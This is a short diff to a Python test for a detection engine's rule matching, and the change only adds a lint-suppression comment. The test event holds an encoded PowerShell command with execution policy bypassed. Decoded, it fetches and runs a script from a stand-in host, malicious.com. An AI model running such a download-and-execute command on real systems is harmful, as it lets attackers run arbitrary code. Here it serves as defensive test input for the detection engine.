@@ -132,7 +132,7 @@ class TestRuleMatching:
 
     def test_suspicious_process(self, engine):
         event = {
-            "message": "powershell -encodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AbQBhAGwAaQBjAGkAbwB1AHMALgBjAG8AbQAvAHAAYQB5AGwAbwBhAGQAJwApAA== --ExecutionPolicy Bypass",
+            "message": "powershell -encodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AbQBhAGwAaQBjAGkAbwB1AHMALgBjAG8AbQAvAHAAYQB5AGwAbwBhAGQAJwApAA== --ExecutionPolicy Bypass",  # noqa: E501
         }
         for _ in range(3):
             result = engine.analyze([event])
